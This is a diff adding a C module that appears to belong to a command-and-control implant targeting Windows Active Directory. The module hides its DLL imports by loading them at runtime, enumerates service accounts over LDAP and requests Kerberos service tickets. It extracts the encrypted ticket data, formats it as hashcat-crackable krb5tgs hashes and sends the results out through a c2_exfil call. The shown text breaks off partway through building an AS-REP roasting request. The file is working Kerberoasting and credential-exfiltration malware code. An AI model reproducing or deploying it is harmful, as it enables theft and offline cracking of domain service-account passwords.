@@ -1,0 +1,1938 @@
+#include "mod_kerberos.h"
+#include "c2_exfil.h"
+#include "c2_cmd.h"
+
+#ifdef _WIN32
+#include <winsock2.h>
+#include <ws2tcpip.h>
+#include <windows.h>
+#include <winldap.h>
+#include <winber.h>
+#include <dsgetdc.h>
+#include <lm.h>
+#define SECURITY_WIN32
+#include <security.h>
+#include <ntsecapi.h>
+#include <bcrypt.h>
+#include <wincrypt.h>
+/* wldap32 and netapi32 loaded at runtime — do NOT add pragma comment or link flags */
+typedef LDAP*            (CDECL *fn_krb_ldap_initA)(PCHAR,ULONG);
+typedef ULONG            (CDECL *fn_krb_ldap_set_option)(LDAP*,int,void*);
+typedef ULONG            (CDECL *fn_krb_ldap_bind_sA)(LDAP*,PCHAR,PCHAR,ULONG);
+typedef ULONG            (CDECL *fn_krb_ldap_unbind)(LDAP*);
+typedef ULONG            (CDECL *fn_krb_ldap_search_sA)(LDAP*,PCHAR,ULONG,PCHAR,PCHAR*,ULONG,LDAPMessage**);
+typedef LDAPMessage*     (CDECL *fn_krb_ldap_first_entry)(LDAP*,LDAPMessage*);
+typedef LDAPMessage*     (CDECL *fn_krb_ldap_next_entry)(LDAP*,LDAPMessage*);
+typedef PCHAR*           (CDECL *fn_krb_ldap_get_valuesA)(LDAP*,LDAPMessage*,PCHAR);
+typedef ULONG            (CDECL *fn_krb_ldap_value_freeA)(PCHAR*);
+typedef ULONG            (CDECL *fn_krb_ldap_msgfree)(LDAPMessage*);
+typedef PCHAR            (CDECL *fn_krb_ldap_get_dnA)(LDAP*,LDAPMessage*);
+typedef VOID             (CDECL *fn_krb_ldap_memfreeA)(PCHAR);
+typedef ULONG            (CDECL *fn_krb_ldap_modify_sA)(LDAP*,PCHAR,LDAPModA**);
+typedef ULONG            (CDECL *fn_krb_ldap_add_sA)(LDAP*,PCHAR,LDAPModA**);
+typedef struct berval**  (CDECL *fn_krb_ldap_get_values_lenA)(LDAP*,LDAPMessage*,PCHAR);
+typedef ULONG            (CDECL *fn_krb_ldap_value_free_len)(struct berval**);
+static HMODULE _g_hLdap_krb = NULL;
+static fn_krb_ldap_initA          _p_krb_ldap_initA          = NULL;
+static fn_krb_ldap_set_option     _p_krb_ldap_set_option     = NULL;
+static fn_krb_ldap_bind_sA        _p_krb_ldap_bind_sA        = NULL;
+static fn_krb_ldap_unbind         _p_krb_ldap_unbind         = NULL;
+static fn_krb_ldap_search_sA      _p_krb_ldap_search_sA      = NULL;
+static fn_krb_ldap_first_entry    _p_krb_ldap_first_entry    = NULL;
+static fn_krb_ldap_next_entry     _p_krb_ldap_next_entry     = NULL;
+static fn_krb_ldap_get_valuesA    _p_krb_ldap_get_valuesA    = NULL;
+static fn_krb_ldap_value_freeA    _p_krb_ldap_value_freeA    = NULL;
+static fn_krb_ldap_msgfree        _p_krb_ldap_msgfree        = NULL;
+static fn_krb_ldap_get_dnA        _p_krb_ldap_get_dnA        = NULL;
+static fn_krb_ldap_memfreeA       _p_krb_ldap_memfreeA       = NULL;
+static fn_krb_ldap_modify_sA      _p_krb_ldap_modify_sA      = NULL;
+static fn_krb_ldap_add_sA         _p_krb_ldap_add_sA         = NULL;
+static fn_krb_ldap_get_values_lenA _p_krb_ldap_get_values_lenA = NULL;
+static fn_krb_ldap_value_free_len  _p_krb_ldap_value_free_len  = NULL;
+static void _krb_ldap_load(void) {
+    if (_g_hLdap_krb) return;
+    _g_hLdap_krb = LoadLibraryA("wldap32.dll");
+    if (!_g_hLdap_krb) return;
+    _p_krb_ldap_initA          = (fn_krb_ldap_initA)GetProcAddress(_g_hLdap_krb, "ldap_initA");
+    _p_krb_ldap_set_option     = (fn_krb_ldap_set_option)GetProcAddress(_g_hLdap_krb, "ldap_set_option");
+    _p_krb_ldap_bind_sA        = (fn_krb_ldap_bind_sA)GetProcAddress(_g_hLdap_krb, "ldap_bind_sA");
+    _p_krb_ldap_unbind         = (fn_krb_ldap_unbind)GetProcAddress(_g_hLdap_krb, "ldap_unbind");
+    _p_krb_ldap_search_sA      = (fn_krb_ldap_search_sA)GetProcAddress(_g_hLdap_krb, "ldap_search_sA");
+    _p_krb_ldap_first_entry    = (fn_krb_ldap_first_entry)GetProcAddress(_g_hLdap_krb, "ldap_first_entry");
+    _p_krb_ldap_next_entry     = (fn_krb_ldap_next_entry)GetProcAddress(_g_hLdap_krb, "ldap_next_entry");
+    _p_krb_ldap_get_valuesA    = (fn_krb_ldap_get_valuesA)GetProcAddress(_g_hLdap_krb, "ldap_get_valuesA");
+    _p_krb_ldap_value_freeA    = (fn_krb_ldap_value_freeA)GetProcAddress(_g_hLdap_krb, "ldap_value_freeA");
+    _p_krb_ldap_msgfree        = (fn_krb_ldap_msgfree)GetProcAddress(_g_hLdap_krb, "ldap_msgfree");
+    _p_krb_ldap_get_dnA        = (fn_krb_ldap_get_dnA)GetProcAddress(_g_hLdap_krb, "ldap_get_dnA");
+    _p_krb_ldap_memfreeA       = (fn_krb_ldap_memfreeA)GetProcAddress(_g_hLdap_krb, "ldap_memfreeA");
+    _p_krb_ldap_modify_sA      = (fn_krb_ldap_modify_sA)GetProcAddress(_g_hLdap_krb, "ldap_modify_sA");
+    _p_krb_ldap_add_sA         = (fn_krb_ldap_add_sA)GetProcAddress(_g_hLdap_krb, "ldap_add_sA");
+    _p_krb_ldap_get_values_lenA = (fn_krb_ldap_get_values_lenA)GetProcAddress(_g_hLdap_krb, "ldap_get_values_lenA");
+    _p_krb_ldap_value_free_len  = (fn_krb_ldap_value_free_len)GetProcAddress(_g_hLdap_krb, "ldap_value_free_len");
+}
+#define ldap_initA(h,p)               (_krb_ldap_load(), _p_krb_ldap_initA ? _p_krb_ldap_initA(h,p) : NULL)
+#define ldap_set_option(l,o,v)        (_krb_ldap_load(), _p_krb_ldap_set_option ? _p_krb_ldap_set_option(l,o,v) : LDAP_NOT_SUPPORTED)
+#define ldap_bind_sA(l,d,c,m)         (_krb_ldap_load(), _p_krb_ldap_bind_sA ? _p_krb_ldap_bind_sA(l,d,c,m) : LDAP_NOT_SUPPORTED)
+#define ldap_unbind(l)                (_krb_ldap_load(), _p_krb_ldap_unbind ? _p_krb_ldap_unbind(l) : (ULONG)0)
+#define ldap_search_sA(l,b,s,f,a,o,r) (_krb_ldap_load(), _p_krb_ldap_search_sA ? _p_krb_ldap_search_sA(l,b,s,f,a,o,r) : LDAP_NOT_SUPPORTED)
+#define ldap_first_entry(l,m)         (_krb_ldap_load(), _p_krb_ldap_first_entry ? _p_krb_ldap_first_entry(l,m) : NULL)
+#define ldap_next_entry(l,e)          (_krb_ldap_load(), _p_krb_ldap_next_entry ? _p_krb_ldap_next_entry(l,e) : NULL)
+#define ldap_get_valuesA(l,e,a)       (_krb_ldap_load(), _p_krb_ldap_get_valuesA ? _p_krb_ldap_get_valuesA(l,e,a) : NULL)
+#define ldap_value_freeA(v)           (_krb_ldap_load(), _p_krb_ldap_value_freeA ? _p_krb_ldap_value_freeA(v) : (ULONG)0)
+#define ldap_msgfree(m)               (_krb_ldap_load(), _p_krb_ldap_msgfree ? _p_krb_ldap_msgfree(m) : (ULONG)0)
+#define ldap_get_dnA(l,e)             (_krb_ldap_load(), _p_krb_ldap_get_dnA ? _p_krb_ldap_get_dnA(l,e) : NULL)
+#define ldap_memfreeA(p)              (_krb_ldap_load(), _p_krb_ldap_memfreeA ? _p_krb_ldap_memfreeA(p) : (void)0)
+#define ldap_modify_sA(l,d,m)         (_krb_ldap_load(), _p_krb_ldap_modify_sA ? _p_krb_ldap_modify_sA(l,d,m) : LDAP_NOT_SUPPORTED)
+#define ldap_add_sA(l,d,m)            (_krb_ldap_load(), _p_krb_ldap_add_sA ? _p_krb_ldap_add_sA(l,d,m) : LDAP_NOT_SUPPORTED)
+#define ldap_get_values_lenA(l,e,a)   (_krb_ldap_load(), _p_krb_ldap_get_values_lenA ? _p_krb_ldap_get_values_lenA(l,e,a) : NULL)
+#define ldap_value_free_len(v)        (_krb_ldap_load(), _p_krb_ldap_value_free_len ? _p_krb_ldap_value_free_len(v) : (ULONG)0)
+typedef DWORD (WINAPI *fn_krb_DsGetDcNameA)(LPCSTR,LPCSTR,GUID*,LPCSTR,ULONG,PDOMAIN_CONTROLLER_INFOA*);
+typedef NET_API_STATUS (WINAPI *fn_krb_NetApiBufferFree)(LPVOID);
+static HMODULE _g_hNet_krb = NULL;
+static fn_krb_DsGetDcNameA     _p_krb_DsGetDcNameA    = NULL;
+static fn_krb_NetApiBufferFree _p_krb_NetApiBufferFree = NULL;
+static void _krb_net_load(void) {
+    if (_g_hNet_krb) return;
+    _g_hNet_krb = LoadLibraryA("netapi32.dll");
+    if (!_g_hNet_krb) return;
+    _p_krb_DsGetDcNameA    = (fn_krb_DsGetDcNameA)GetProcAddress(_g_hNet_krb, "DsGetDcNameA");
+    _p_krb_NetApiBufferFree = (fn_krb_NetApiBufferFree)GetProcAddress(_g_hNet_krb, "NetApiBufferFree");
+}
+#define DsGetDcNameA(a,b,c,d,e,f)  (_krb_net_load(), _p_krb_DsGetDcNameA ? _p_krb_DsGetDcNameA(a,b,c,d,e,f) : ERROR_NOT_SUPPORTED)
+#define NetApiBufferFree(p)         (_krb_net_load(), _p_krb_NetApiBufferFree ? _p_krb_NetApiBufferFree(p) : (NET_API_STATUS)0)
+/* secur32 loaded at runtime — do NOT add pragma comment or link flags */
+typedef SECURITY_STATUS (WINAPI *fn_krb_AcqCred)(SEC_CHAR*,SEC_CHAR*,ULONG,PLUID,PVOID,SEC_GET_KEY_FN,PVOID,PCredHandle,PTimeStamp);
+typedef SECURITY_STATUS (WINAPI *fn_krb_InitSecCtx)(PCredHandle,PCtxtHandle,SEC_CHAR*,ULONG,ULONG,ULONG,PSecBufferDesc,ULONG,PCtxtHandle,PSecBufferDesc,PULONG,PTimeStamp);
+typedef SECURITY_STATUS (WINAPI *fn_krb_DelSecCtx)(PCtxtHandle);
+typedef SECURITY_STATUS (WINAPI *fn_krb_FreeCtxBuf)(PVOID);
+typedef SECURITY_STATUS (WINAPI *fn_krb_FreeCred)(PCredHandle);
+typedef NTSTATUS (WINAPI *fn_krb_LsaConnect)(PHANDLE);
+typedef NTSTATUS (WINAPI *fn_krb_LsaLookupPkg)(HANDLE,PLSA_STRING,PULONG);
+typedef NTSTATUS (WINAPI *fn_krb_LsaCallPkg)(HANDLE,ULONG,PVOID,ULONG,PVOID*,PULONG,PNTSTATUS);
+typedef NTSTATUS (WINAPI *fn_krb_LsaDeregister)(HANDLE);
+typedef NTSTATUS (WINAPI *fn_krb_LsaFreeRet)(PVOID);
+static HMODULE _g_hSec_krb = NULL;
+static fn_krb_AcqCred      _p_krb_AcqCred      = NULL;
+static fn_krb_InitSecCtx   _p_krb_InitSecCtx   = NULL;
+static fn_krb_DelSecCtx    _p_krb_DelSecCtx    = NULL;
+static fn_krb_FreeCtxBuf   _p_krb_FreeCtxBuf   = NULL;
+static fn_krb_FreeCred     _p_krb_FreeCred     = NULL;
+static fn_krb_LsaConnect   _p_krb_LsaConnect   = NULL;
+static fn_krb_LsaLookupPkg _p_krb_LsaLookupPkg = NULL;
+static fn_krb_LsaCallPkg   _p_krb_LsaCallPkg   = NULL;
+static fn_krb_LsaDeregister _p_krb_LsaDeregister = NULL;
+static fn_krb_LsaFreeRet   _p_krb_LsaFreeRet   = NULL;
+static void _krb_sec_load(void) {
+    if (_g_hSec_krb) return;
+    _g_hSec_krb = LoadLibraryA("secur32.dll");
+    if (!_g_hSec_krb) return;
+    _p_krb_AcqCred      = (fn_krb_AcqCred)GetProcAddress(_g_hSec_krb, "AcquireCredentialsHandleA");
+    _p_krb_InitSecCtx   = (fn_krb_InitSecCtx)GetProcAddress(_g_hSec_krb, "InitializeSecurityContextA");
+    _p_krb_DelSecCtx    = (fn_krb_DelSecCtx)GetProcAddress(_g_hSec_krb, "DeleteSecurityContext");
+    _p_krb_FreeCtxBuf   = (fn_krb_FreeCtxBuf)GetProcAddress(_g_hSec_krb, "FreeContextBuffer");
+    _p_krb_FreeCred     = (fn_krb_FreeCred)GetProcAddress(_g_hSec_krb, "FreeCredentialsHandle");
+    _p_krb_LsaConnect   = (fn_krb_LsaConnect)GetProcAddress(_g_hSec_krb, "LsaConnectUntrusted");
+    _p_krb_LsaLookupPkg = (fn_krb_LsaLookupPkg)GetProcAddress(_g_hSec_krb, "LsaLookupAuthenticationPackage");
+    _p_krb_LsaCallPkg   = (fn_krb_LsaCallPkg)GetProcAddress(_g_hSec_krb, "LsaCallAuthenticationPackage");
+    _p_krb_LsaDeregister = (fn_krb_LsaDeregister)GetProcAddress(_g_hSec_krb, "LsaDeregisterLogonProcess");
+    _p_krb_LsaFreeRet   = (fn_krb_LsaFreeRet)GetProcAddress(_g_hSec_krb, "LsaFreeReturnBuffer");
+}
+#define AcquireCredentialsHandleA(a,b,c,d,e,f,g,h,i) (_krb_sec_load(), _p_krb_AcqCred ? _p_krb_AcqCred(a,b,c,d,e,f,g,h,i) : SEC_E_SECPKG_NOT_FOUND)
+#define InitializeSecurityContextA(a,b,c,d,e,f,g,h,i,j,k,l) (_krb_sec_load(), _p_krb_InitSecCtx ? _p_krb_InitSecCtx(a,b,c,d,e,f,g,h,i,j,k,l) : SEC_E_SECPKG_NOT_FOUND)
+#define DeleteSecurityContext(c)   (_krb_sec_load(), _p_krb_DelSecCtx ? _p_krb_DelSecCtx(c) : SEC_E_INVALID_HANDLE)
+#define FreeContextBuffer(p)       (_krb_sec_load(), _p_krb_FreeCtxBuf ? _p_krb_FreeCtxBuf(p) : SEC_E_INVALID_HANDLE)
+#define FreeCredentialsHandle(c)   (_krb_sec_load(), _p_krb_FreeCred ? _p_krb_FreeCred(c) : SEC_E_INVALID_HANDLE)
+#define LsaConnectUntrusted(h)     (_krb_sec_load(), _p_krb_LsaConnect ? _p_krb_LsaConnect(h) : ((NTSTATUS)0xC0000001L))
+#define LsaLookupAuthenticationPackage(h,n,i) (_krb_sec_load(), _p_krb_LsaLookupPkg ? _p_krb_LsaLookupPkg(h,n,i) : ((NTSTATUS)0xC0000001L))
+#define LsaCallAuthenticationPackage(h,i,b,l,r,s,p) (_krb_sec_load(), _p_krb_LsaCallPkg ? _p_krb_LsaCallPkg(h,i,b,l,r,s,p) : ((NTSTATUS)0xC0000001L))
+#define LsaDeregisterLogonProcess(h) (_krb_sec_load(), _p_krb_LsaDeregister ? _p_krb_LsaDeregister(h) : ((NTSTATUS)0xC0000001L))
+#define LsaFreeReturnBuffer(b)      (_krb_sec_load(), _p_krb_LsaFreeRet ? _p_krb_LsaFreeRet(b) : ((NTSTATUS)0xC0000001L))
+#endif
+
+#include <stdio.h>
+#include <string.h>
+#include <stdlib.h>
+#include <stdarg.h>
+#include <ctype.h>
+
+int mod_kerberos_init(void) { return 0; }
+void mod_kerberos_cleanup(void) {}
+
+#ifdef _WIN32
+
+/* ── output buffer ── */
+#define KRB_BUF_SZ 1048576
+static char krb_buf[KRB_BUF_SZ];
+static int  krb_pos = 0;
+
+static void krb_reset(void) { krb_pos = 0; krb_buf[0] = '\0'; }
+
+static void krb_append(const char *fmt, ...) {
+    va_list args;
+    va_start(args, fmt);
+    int rem = KRB_BUF_SZ - krb_pos;
+    if (rem > 1) {
+        int w = vsnprintf(krb_buf + krb_pos, rem, fmt, args);
+        if (w > 0 && w < rem) krb_pos += w;
+    }
+    va_end(args);
+}
+
+static void krb_flush(void) {
+    if (krb_pos > 0)
+        c2_exfil("KERBEROS", krb_buf, krb_pos);
+    krb_reset();
+}
+
+static void hex_encode(const unsigned char *data, size_t len, char *out, size_t out_sz) {
+    size_t j = 0;
+    for (size_t i = 0; i < len && j + 2 < out_sz; i++) {
+        out[j++] = "0123456789abcdef"[data[i] >> 4];
+        out[j++] = "0123456789abcdef"[data[i] & 0xf];
+    }
+    out[j] = '\0';
+}
+
+/* ── LDAP connection (same pattern as adenum) ── */
+
+static LDAP *krb_ldap = NULL;
+static char  krb_base_dn[512] = {0};
+static char  krb_domain[256] = {0};
+static char  krb_dc[256] = {0};
+
+static int krb_ldap_connect(void) {
+    if (krb_ldap) return 0;
+
+    PDOMAIN_CONTROLLER_INFOA dci = NULL;
+    DWORD r = DsGetDcNameA(NULL, NULL, NULL, NULL,
+                           DS_DIRECTORY_SERVICE_REQUIRED | DS_RETURN_DNS_NAME, &dci);
+    if (r != ERROR_SUCCESS || !dci) return -1;
+
+    char *dc = dci->DomainControllerName;
+    while (*dc == '\\') dc++;
+    strncpy(krb_dc, dc, sizeof(krb_dc) - 1);
+
+    krb_ldap = ldap_initA(dc, LDAP_PORT);
+    if (!krb_ldap) { NetApiBufferFree(dci); return -1; }
+
+    ULONG version = LDAP_VERSION3;
+    ldap_set_option(krb_ldap, LDAP_OPT_PROTOCOL_VERSION, &version);
+    ULONG refopt = 0;
+    ldap_set_option(krb_ldap, LDAP_OPT_REFERRALS, &refopt);
+
+    r = ldap_bind_sA(krb_ldap, NULL, NULL, LDAP_AUTH_NEGOTIATE);
+    if (r != LDAP_SUCCESS) {
+        ldap_unbind(krb_ldap);
+        krb_ldap = NULL;
+        NetApiBufferFree(dci);
+        return -1;
+    }
+
+    strncpy(krb_domain, dci->DomainName ? dci->DomainName : "", sizeof(krb_domain) - 1);
+
+    krb_base_dn[0] = '\0';
+    char *p = dci->DomainName;
+    int first = 1;
+    while (p && *p) {
+        char *dot = strchr(p, '.');
+        int len = dot ? (int)(dot - p) : (int)strlen(p);
+        char part[128];
+        snprintf(part, sizeof(part), "%sDC=%.*s", first ? "" : ",", len, p);
+        strcat(krb_base_dn, part);
+        first = 0;
+        p = dot ? dot + 1 : NULL;
+    }
+
+    NetApiBufferFree(dci);
+    return 0;
+}
+
+static void krb_ldap_disconnect(void) {
+    if (krb_ldap) {
+        ldap_unbind(krb_ldap);
+        krb_ldap = NULL;
+    }
+}
+
+static char *krb_get_attr(LDAPMessage *entry, const char *name) {
+    char **vals = ldap_get_valuesA(krb_ldap, entry, (char *)name);
+    if (!vals || !vals[0]) return NULL;
+    static char buf[2048];
+    strncpy(buf, vals[0], sizeof(buf) - 1);
+    buf[sizeof(buf) - 1] = '\0';
+    ldap_value_freeA(vals);
+    return buf;
+}
+
+/* ── DER / ASN.1 parser (minimal, for AP-REQ ticket extraction) ── */
+
+static int der_read_len(const unsigned char *p, size_t max, size_t *out_len, size_t *hdr_sz) {
+    if (max < 1) return -1;
+    if (p[0] < 0x80) {
+        *out_len = p[0];
+        *hdr_sz = 1;
+        return 0;
+    }
+    int nb = p[0] & 0x7f;
+    if (nb == 0 || nb > 4 || (size_t)(nb + 1) > max) return -1;
+    size_t val = 0;
+    for (int i = 1; i <= nb; i++)
+        val = (val << 8) | p[i];
+    *out_len = val;
+    *hdr_sz = 1 + nb;
+    return 0;
+}
+
+typedef struct { const unsigned char *data; size_t len; } der_t;
+
+static int der_enter(const unsigned char *buf, size_t buf_len, unsigned char *tag, der_t *inner) {
+    if (buf_len < 2) return -1;
+    *tag = buf[0];
+    size_t clen, hdr;
+    if (der_read_len(buf + 1, buf_len - 1, &clen, &hdr) < 0) return -1;
+    size_t total_hdr = 1 + hdr;
+    if (total_hdr + clen > buf_len) return -1;
+    inner->data = buf + total_hdr;
+    inner->len = clen;
+    return 0;
+}
+
+static int der_next(const unsigned char *buf, size_t buf_len, der_t *elem, size_t *consumed) {
+    if (buf_len < 2) return -1;
+    size_t clen, hdr;
+    if (der_read_len(buf + 1, buf_len - 1, &clen, &hdr) < 0) return -1;
+    size_t total = 1 + hdr + clen;
+    if (total > buf_len) return -1;
+    elem->data = buf;
+    elem->len = total;
+    *consumed = total;
+    return 0;
+}
+
+static int der_find_ctx(const unsigned char *seq, size_t seq_len, unsigned char ctx_num, der_t *out) {
+    unsigned char want = 0xa0 | ctx_num;
+    size_t off = 0;
+    while (off < seq_len) {
+        der_t elem;
+        size_t consumed;
+        if (der_next(seq + off, seq_len - off, &elem, &consumed) < 0) break;
+        if (elem.data[0] == want) {
+            size_t clen, hdr;
+            if (der_read_len(elem.data + 1, elem.len - 1, &clen, &hdr) < 0) return -1;
+            out->data = elem.data + 1 + hdr;
+            out->len = clen;
+            return 0;
+        }
+        off += consumed;
+    }
+    return -1;
+}
+
+static int der_get_int(const unsigned char *data, size_t len, int *val) {
+    unsigned char tag;
+    der_t inner;
+    if (der_enter(data, len, &tag, &inner) < 0 || tag != 0x02) return -1;
+    int v = 0;
+    for (size_t i = 0; i < inner.len; i++)
+        v = (v << 8) | inner.data[i];
+    *val = v;
+    return 0;
+}
+
+/* extract ticket enc-part from an SSPI output token (may be GSSAPI-wrapped or raw AP-REQ) */
+static int extract_tgs_ticket(const unsigned char *token, size_t token_len,
+                              int *out_etype, const unsigned char **out_cipher, size_t *out_cipher_len) {
+    const unsigned char *apreq = token;
+    size_t apreq_len = token_len;
+
+    /* strip GSSAPI wrapper if present: APPLICATION 0 -> OID -> AP-REQ */
+    if (token_len > 2 && token[0] == 0x60) {
+        der_t gss_inner;
+        unsigned char t;
+        if (der_enter(token, token_len, &t, &gss_inner) == 0) {
+            const unsigned char *p = gss_inner.data;
+            size_t rem = gss_inner.len;
+            /* skip OID */
+            if (rem > 2 && p[0] == 0x06) {
+                size_t oid_total = 2 + p[1];
+                if (oid_total <= rem) { p += oid_total; rem -= oid_total; }
+            }
+            /* skip optional deleg flag (0x01 0x01 0x00) */
+            if (rem > 2 && p[0] == 0x01 && p[1] == 0x01) { p += 3; rem -= 3; }
+            apreq = p;
+            apreq_len = rem;
+        }
+    }
+
+    /* AP-REQ is APPLICATION 14 */
+    if (apreq_len < 2) return -1;
+    unsigned char tag;
+    der_t ap_inner;
+    if (der_enter(apreq, apreq_len, &tag, &ap_inner) < 0) return -1;
+    if ((tag & 0x1f) != 14 && tag != 0x6e) return -1;
+
+    /* AP-REQ -> SEQUENCE */
+    der_t seq;
+    if (der_enter(ap_inner.data, ap_inner.len, &tag, &seq) < 0 || tag != 0x30) return -1;
+
+    /* find [3] = ticket */
+    der_t tkt_ctx;
+    if (der_find_ctx(seq.data, seq.len, 3, &tkt_ctx) < 0) return -1;
+
+    /* ticket is APPLICATION 1 -> SEQUENCE */
+    der_t tkt_app;
+    if (der_enter(tkt_ctx.data, tkt_ctx.len, &tag, &tkt_app) < 0) return -1;
+    der_t tkt_seq;
+    if (der_enter(tkt_app.data, tkt_app.len, &tag, &tkt_seq) < 0 || tag != 0x30) return -1;
+
+    /* find [3] = enc-part within ticket */
+    der_t enc_ctx;
+    if (der_find_ctx(tkt_seq.data, tkt_seq.len, 3, &enc_ctx) < 0) return -1;
+
+    /* EncryptedData: SEQUENCE { [0] etype, [1] kvno (opt), [2] cipher } */
+    der_t enc_seq;
+    if (der_enter(enc_ctx.data, enc_ctx.len, &tag, &enc_seq) < 0 || tag != 0x30) return -1;
+
+    /* [0] etype */
+    der_t etype_ctx;
+    if (der_find_ctx(enc_seq.data, enc_seq.len, 0, &etype_ctx) < 0) return -1;
+    int etype;
+    if (der_get_int(etype_ctx.data, etype_ctx.len, &etype) < 0) return -1;
+
+    /* [2] cipher */
+    der_t cipher_ctx;
+    if (der_find_ctx(enc_seq.data, enc_seq.len, 2, &cipher_ctx) < 0) return -1;
+    der_t cipher_oct;
+    if (der_enter(cipher_ctx.data, cipher_ctx.len, &tag, &cipher_oct) < 0 || tag != 0x04) return -1;
+
+    *out_etype = etype;
+    *out_cipher = cipher_oct.data;
+    *out_cipher_len = cipher_oct.len;
+    return 0;
+}
+
+/* format hashcat-compatible krb5tgs hash */
+static void format_tgs_hash(const char *user, const char *realm, const char *spn,
+                            int etype, const unsigned char *cipher, size_t cipher_len) {
+    if (cipher_len < 16) return;
+
+    char *checksum_hex = (char *)malloc(cipher_len * 2 + 2);
+    char *edata_hex = (char *)malloc(cipher_len * 2 + 2);
+    if (!checksum_hex || !edata_hex) { free(checksum_hex); free(edata_hex); return; }
+
+    if (etype == 23) {
+        hex_encode(cipher, 16, checksum_hex, cipher_len * 2 + 2);
+        hex_encode(cipher + 16, cipher_len - 16, edata_hex, cipher_len * 2 + 2);
+    } else if (etype == 17 || etype == 18) {
+        size_t ck_sz = 12;
+        if (cipher_len < ck_sz) { free(checksum_hex); free(edata_hex); return; }
+        hex_encode(cipher + cipher_len - ck_sz, ck_sz, checksum_hex, cipher_len * 2 + 2);
+        hex_encode(cipher, cipher_len - ck_sz, edata_hex, cipher_len * 2 + 2);
+    } else {
+        hex_encode(cipher, 16, checksum_hex, cipher_len * 2 + 2);
+        hex_encode(cipher + 16, cipher_len - 16, edata_hex, cipher_len * 2 + 2);
+    }
+
+    krb_append("$krb5tgs$%d$*%s$%s$%s*$%s$%s\n", etype, user, realm, spn, checksum_hex, edata_hex);
+
+    free(checksum_hex);
+    free(edata_hex);
+}
+
+/* ── Kerberoasting ── */
+
+static void do_kerberoast(void) {
+    if (krb_ldap_connect() < 0) {
+        krb_append("{\"error\":\"LDAP connect failed\"}\n");
+        krb_flush();
+        return;
+    }
+
+    char *attrs[] = {"sAMAccountName", "servicePrincipalName", NULL};
+    char filter[] = "(&(servicePrincipalName=*)(objectCategory=person)(objectClass=user)"
+                    "(!(userAccountControl:1.2.840.113556.1.4.803:=2)))";
+
+    LDAPMessage *res = NULL;
+    ULONG rc = ldap_search_sA(krb_ldap, krb_base_dn, LDAP_SCOPE_SUBTREE, filter, attrs, 0, &res);
+    if (rc != LDAP_SUCCESS || !res) {
+        krb_append("{\"error\":\"SPN LDAP search failed\"}\n");
+        krb_flush();
+        return;
+    }
+
+    int count = 0;
+    krb_append("{\"type\":\"kerberoast\",\"hashes\":[\n");
+
+    char realm[256];
+    strncpy(realm, krb_domain, sizeof(realm) - 1);
+    for (char *r = realm; *r; r++) *r = (char)toupper((unsigned char)*r);
+
+    for (LDAPMessage *e = ldap_first_entry(krb_ldap, res); e; e = ldap_next_entry(krb_ldap, e)) {
+        char *user = krb_get_attr(e, "sAMAccountName");
+        if (!user) continue;
+        char user_copy[256];
+        strncpy(user_copy, user, sizeof(user_copy) - 1);
+        user_copy[sizeof(user_copy) - 1] = '\0';
+
+        char **spns = ldap_get_valuesA(krb_ldap, e, "servicePrincipalName");
+        if (!spns) continue;
+
+        for (int i = 0; spns[i]; i++) {
+            char *spn = spns[i];
+
+            CredHandle hCred;
+            TimeStamp lifetime;
+            SECURITY_STATUS ss = AcquireCredentialsHandleA(NULL, "Kerberos",
+                SECPKG_CRED_OUTBOUND, NULL, NULL, NULL, NULL, &hCred, &lifetime);
+            if (ss != SEC_E_OK) continue;
+
+            SecBufferDesc outDesc;
+            SecBuffer outBuf;
+            outBuf.BufferType = SECBUFFER_TOKEN;
+            outBuf.cbBuffer = 0;
+            outBuf.pvBuffer = NULL;
+            outDesc.ulVersion = SECBUFFER_VERSION;
+            outDesc.cBuffers = 1;
+            outDesc.pBuffers = &outBuf;
+
+            CtxtHandle hCtx;
+            ULONG attrs_out;
+            ss = InitializeSecurityContextA(&hCred, NULL, spn,
+                ISC_REQ_ALLOCATE_MEMORY | ISC_REQ_DELEGATE | ISC_REQ_MUTUAL_AUTH,
+                0, SECURITY_NATIVE_DREP, NULL, 0, &hCtx, &outDesc, &attrs_out, &lifetime);
+
+            if (ss == SEC_E_OK || ss == SEC_I_CONTINUE_NEEDED) {
+                if (outBuf.pvBuffer && outBuf.cbBuffer > 0) {
+                    int etype;
+                    const unsigned char *cipher;
+                    size_t cipher_len;
+                    if (extract_tgs_ticket((const unsigned char *)outBuf.pvBuffer, outBuf.cbBuffer,
+                                          &etype, &cipher, &cipher_len) == 0) {
+                        if (count > 0) krb_append(",\n");
+                        krb_append("\"");
+                        format_tgs_hash(user_copy, realm, spn, etype, cipher, cipher_len);
+                        /* trim trailing newline inside the quote */
+                        if (krb_pos > 0 && krb_buf[krb_pos - 1] == '\n') krb_pos--;
+                        krb_append("\"");
+                        count++;
+                    }
+                }
+                FreeContextBuffer(outBuf.pvBuffer);
+                DeleteSecurityContext(&hCtx);
+            }
+            FreeCredentialsHandle(&hCred);
+        }
+        ldap_value_freeA(spns);
+    }
+
+    ldap_msgfree(res);
+    krb_append("\n],\"count\":%d}\n", count);
+    krb_flush();
+}
+
+/* ── AS-REP Roasting ── */
+
+/* minimal ASN.1 DER builder */
+static size_t asn1_len_bytes(size_t len) {
+    if (len < 0x80) return 1;
+    if (len < 0x100) return 2;
+    if (len < 0x10000) return 3;
+    return 4;
+}
+
+static size_t asn1_write_len(unsigned char *buf, size_t len) {
+    if (len < 0x80) { buf[0] = (unsigned char)len; return 1; }
+    if (len < 0x100) { buf[0] = 0x81; buf[1] = (unsigned char)len; return 2; }
+    buf[0] = 0x82; buf[1] = (unsigned char)(len >> 8); buf[2] = (unsigned char)len; return 3;
+}
+
+static size_t asn1_write_int(unsigned char *buf, int val) {
+    buf[0] = 0x02;
+    if (val < 0x80) { buf[1] = 1; buf[2] = (unsigned char)val; return 3; }
+    if (val < 0x8000) { buf[1] = 2; buf[2] = (unsigned char)(val >> 8); buf[3] = (unsigned char)val; return 4; }
+    buf[1] = 4;
+    buf[2] = (unsigned char)(val >> 24); buf[3] = (unsigned char)(val >> 16);
+    buf[4] = (unsigned char)(val >> 8);  buf[5] = (unsigned char)val;
+    return 6;
+}
+
+static size_t asn1_write_string(unsigned char *buf, unsigned char tag, const char *s) {
+    size_t slen = strlen(s);
+    buf[0] = tag;
+    size_t hdr = asn1_write_len(buf + 1, slen);
+    memcpy(buf + 1 + hdr, s, slen);
+    return 1 + hdr + slen;
+}
+
+static size_t build_as_req(unsigned char *out, size_t out_sz, const char *user, const char *realm) {
+    unsigned char body[2048];
+    size_t bp = 0;
+
+    /* [0] kdc-options: BIT STRING = forwardable|renewable|canonicalize|renewable-ok */
+    body[bp++] = 0xa0;
+    body[bp++] = 7;
